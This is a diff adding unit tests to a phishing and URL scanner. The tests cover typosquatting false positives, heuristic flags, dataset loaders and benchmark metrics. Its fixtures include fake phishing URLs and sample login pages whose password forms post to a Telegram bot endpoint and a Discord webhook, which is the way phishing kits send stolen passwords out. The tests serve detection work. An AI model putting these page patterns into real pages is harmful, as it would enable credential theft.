@@ -10,10 +10,21 @@ Unit test suite for URL Scanner v2 features:
   - Scan History (SQLite storage, queries, search, export)
   - Threat Graph (entity modeling, ASCII rendering, DOT/HTML export)
 """
+import json
 import os
 import tempfile
 import unittest
+import zipfile
 from unittest.mock import MagicMock, patch
+
+from benchmark import (
+    compute_histogram_stats,
+    compute_roc_auc_from_histograms,
+    metrics_from_histograms,
+    run_benchmark,
+)
+from dataset_loader import iter_dataset_records, normalize_label
+from pipeline import run_offline_pipeline
 
 from cert_transparency import check_certificate_transparency
 from history import (
@@ -106,6 +117,19 @@ class TestTyposquattingDetection(unittest.TestCase):
         self.assertFalse(res["is_typosquat"])
         self.assertIsNone(res["matched_brand"])
 
+    def test_cross_brand_official_and_dictionary_words_not_flagged(self):
+        # citibank.com must not false-positive as icicibank edit-distance-2
+        res_citi = detect_typosquatting("citibank.com", registered_domain="citibank.com")
+        self.assertFalse(res_citi["is_typosquat"])
+
+        # Common English word 'finance' must not false-positive as 'binance' bitsquatting
+        res_fin = detect_typosquatting("finance.gov.au", registered_domain="finance.gov.au")
+        self.assertFalse(res_fin["is_typosquat"])
+
+        # 'telegraph.co.uk' must not false-positive as 'telegram'
+        res_tel = detect_typosquatting("telegraph.co.uk", registered_domain="telegraph.co.uk")
+        self.assertFalse(res_tel["is_typosquat"])
+
 
 class TestRedirectAnalysis(unittest.TestCase):
     def test_protocol_downgrade(self):
@@ -154,6 +178,29 @@ class TestPhishingDetector(unittest.TestCase):
         res = analyze_phishing(parsed, html_body=html_sample)
         self.assertFalse(res["is_phishing"])
         self.assertIsNone(res["targeted_brand"])
+
+    def test_benign_login_with_meta_and_apple_tags_not_false_flagged(self):
+        parsed = parse_url("https://www.jpmorgan.com/login")
+        html_sample = """
+        <html>
+          <head>
+            <meta charset="utf-8">
+            <meta name="viewport" content="width=device-width, initial-scale=1">
+            <link rel="apple-touch-icon" href="/icon.png">
+            <script src="https://www.googletagmanager.com/gtag/js?id=G-123"></script>
+            <title>JPMorgan Chase - Sign In</title>
+          </head>
+          <body>
+            <form action="/auth" method="POST">
+              <input type="password" name="pw">
+            </form>
+            <footer>Follow us on Facebook or Sign in with Google</footer>
+          </body>
+        </html>
+        """
+        res = analyze_phishing(parsed, html_body=html_sample)
+        self.assertIsNone(res["targeted_brand"])
+        self.assertFalse(res["is_phishing"])
 
 
 class TestURLhaus(unittest.TestCase):
@@ -376,6 +423,17 @@ class TestHeuristicsObfuscatedIP(unittest.TestCase):
         self.assertTrue(any("raw IP address" in f for f in res["flags"]))
         self.assertFalse(any("obfuscated IP" in f for f in res["flags"]))
 
+    def test_extended_free_hosting_and_blogspot_cctlds(self):
+        for test_url in (
+            "https://trezor-suitte.blogspot.pt/",
+            "https://att-109458.weeblysite.com/",
+            "https://pub-1234.r2.dev/login.html",
+        ):
+            parsed = parse_url(test_url)
+            res = score_heuristics(parsed)
+            self.assertGreaterEqual(res["direct_score"], 10)
+            self.assertTrue(any("free/shared hosting" in f for f in res["flags"]))
+
 
 class TestThreatGraphDOMSecurity(unittest.TestCase):
     def test_html_export_escapes_script_breakouts(self):
@@ -404,6 +462,151 @@ class TestThreatGraphDOMSecurity(unittest.TestCase):
         finally:
             if os.path.exists(html_path):
                 os.remove(html_path)
+
+
+class TestDatasetLoader(unittest.TestCase):
+    def test_phiusiil_inverted_labels_and_features(self):
+        # PhiUSIIL raw CSV uses 1 = legitimate, 0 = phishing
+        self.assertEqual(normalize_label("1", "phiusiil"), (0, "benign"))
+        self.assertEqual(normalize_label("0", "phiusiil"), (1, "phishing"))
+
+        fd, csv_path = tempfile.mkstemp(suffix=".csv")
+        os.close(fd)
+        try:
+            with open(csv_path, "w", encoding="utf-8") as f:
+                f.write("URL,Domain,TLD,URLLength,IsDomainIP,IsHTTPS,NoOfSubDomain,HasObfuscation,label\n")
+                f.write("https://www.wikipedia.org,www.wikipedia.org,org,25,0,1,1,0,1\n")
+                f.write("http://login.paypal-verify.xyz/auth,login.paypal-verify.xyz,xyz,36,0,0,1,0,0\n")
+
+            recs = list(iter_dataset_records("phiusiil", file_path=csv_path))
+            self.assertEqual(len(recs), 2)
+            self.assertEqual(recs[0].label, 0)
+            self.assertEqual(recs[0].category, "benign")
+            self.assertEqual(recs[0].features["is_https"], 1)
+            self.assertEqual(recs[1].label, 1)
+            self.assertEqual(recs[1].category, "phishing")
+            self.assertEqual(recs[1].features["is_https"], 0)
+        finally:
+            if os.path.exists(csv_path):
+                os.remove(csv_path)
+
+    def test_kaggle_malicious_and_zip_streaming(self):
+        fd, zip_path = tempfile.mkstemp(suffix=".zip")
+        os.close(fd)
+        try:
+            with zipfile.ZipFile(zip_path, "w") as zf:
+                zf.writestr(
+                    "malicious_phish.csv",
+                    "url,type\nhttps://google.com,benign\nhttp://evil.xyz/login,phishing\nhttp://bad.top/bin.exe,malware\nhttp://hacked.org/index,defacement\n",
+                )
+            recs = list(iter_dataset_records("kaggle_malicious", file_path=zip_path))
+            self.assertEqual(len(recs), 4)
+            self.assertEqual([(r.label, r.category) for r in recs], [(0, "benign"), (1, "phishing"), (1, "malware"), (1, "defacement")])
+        finally:
+            if os.path.exists(zip_path):
+                os.remove(zip_path)
+
+    def test_phishtank_raw_export_schema(self):
+        fd, csv_path = tempfile.mkstemp(suffix=".csv")
+        os.close(fd)
+        try:
+            with open(csv_path, "w", encoding="utf-8") as f:
+                f.write("phish_id,url,verified,online,target\n")
+                f.write("1001,http://paypal-secure-update.xyz/login,yes,yes,PayPal\n")
+                f.write("1002,https://micros0ft-auth.tk/verify,yes,no,Microsoft\n")
+
+            recs = list(iter_dataset_records("phishtank", file_path=csv_path))
+            self.assertEqual(len(recs), 2)
+            self.assertTrue(all(r.label == 1 for r in recs))
+            self.assertEqual(recs[0].target, "PayPal")
+            self.assertEqual(recs[1].target, "Microsoft")
+        finally:
+            if os.path.exists(csv_path):
+                os.remove(csv_path)
+
+
+class TestOfflinePipelineAndBenchmark(unittest.TestCase):
+    def test_offline_pipeline_with_phreshphish_html(self):
+        html_payload = (
+            "<html><head><title>PayPal Sign In</title></head>"
+            "<body><form action='https://api.telegram.org/bot999/sendMessage' method='POST'>"
+            "<input type='password' name='pw'></form></body></html>"
+        )
+        res = run_offline_pipeline("http://account-verify.xyz/signin", html_body=html_payload)
+        self.assertTrue(res["offline"])
+        self.assertGreaterEqual(res["risk"]["score"], 75)
+        self.assertEqual(res["phishing"]["targeted_brand"], "paypal")
+
+    def test_histogram_metrics_and_roc_auc(self):
+        pos_hist = [0] * 101
+        neg_hist = [0] * 101
+        pos_hist[80] = 4
+        neg_hist[10] = 4
+
+        m40 = metrics_from_histograms(pos_hist, neg_hist, 40)
+        self.assertEqual(m40["tp"], 4)
+        self.assertEqual(m40["tn"], 4)
+        self.assertEqual(m40["accuracy"], 1.0)
+        self.assertEqual(m40["f1"], 1.0)
+        self.assertEqual(compute_roc_auc_from_histograms(pos_hist, neg_hist), 1.0)
+
+        # Single-class guard (like PhishTank)
+        empty_neg = [0] * 101
+        self.assertIsNone(compute_roc_auc_from_histograms(pos_hist, empty_neg))
+        m_single = metrics_from_histograms(pos_hist, empty_neg, 40)
+        self.assertIsNone(m_single["fpr"])
+        self.assertEqual(m_single["recall"], 1.0)
+
+        stats = compute_histogram_stats(pos_hist)
+        self.assertEqual(stats["median"], 80)
+
+    def test_end_to_end_benchmark_runner_phreshphish_jsonl(self):
+        fd, jl_path = tempfile.mkstemp(suffix=".jsonl")
+        os.close(fd)
+        rows = [
+            {
+                "url": "http://login.paypal-verify.xyz/auth",
+                "label": "phish",
+                "target": "PayPal",
+                "html": "<form action='https://discord.com/api/webhooks/1/x'><input type='password'></form>",
+            },
+            {
+                "url": "http://g\u043e\u043egle-security.tk/login",
+                "label": "phish",
+                "target": "Google",
+                "html": "<html><title>Google Security Alert</title></html>",
+            },
+            {
+                "url": "https://www.wikipedia.org/wiki/Python",
+                "label": "benign",
+                "target": None,
+                "html": "<html><title>Wikipedia</title><body>Encyclopedia</body></html>",
+            },
+        ]
+        try:
+            with open(jl_path, "w", encoding="utf-8") as f:
+                for r in rows:
+                    f.write(json.dumps(r) + "\n")
+
+            rep = run_benchmark(
+                dataset_key="phreshphish",
+                file_path=jl_path,
+                workers=1,
+                include_html=True,
+                threshold=40,
+                save_report=False,
+                quiet=True,
+            )
+            self.assertEqual(rep["dataset"]["total_evaluated"], 3)
+            self.assertEqual(rep["dataset"]["threat_samples"], 2)
+            self.assertEqual(rep["dataset"]["benign_samples"], 1)
+            self.assertEqual(rep["classification"]["at_active_threshold"]["tp"], 2)
+            self.assertEqual(rep["classification"]["at_active_threshold"]["tn"], 1)
+            self.assertEqual(rep["classification"]["roc_auc"], 1.0)
+            self.assertEqual(rep["detailing"]["brand_attribution"]["exact_or_partial_brand_match"], 2)
+        finally:
+            if os.path.exists(jl_path):
+                os.remove(jl_path)
 
 
 if __name__ == "__main__":
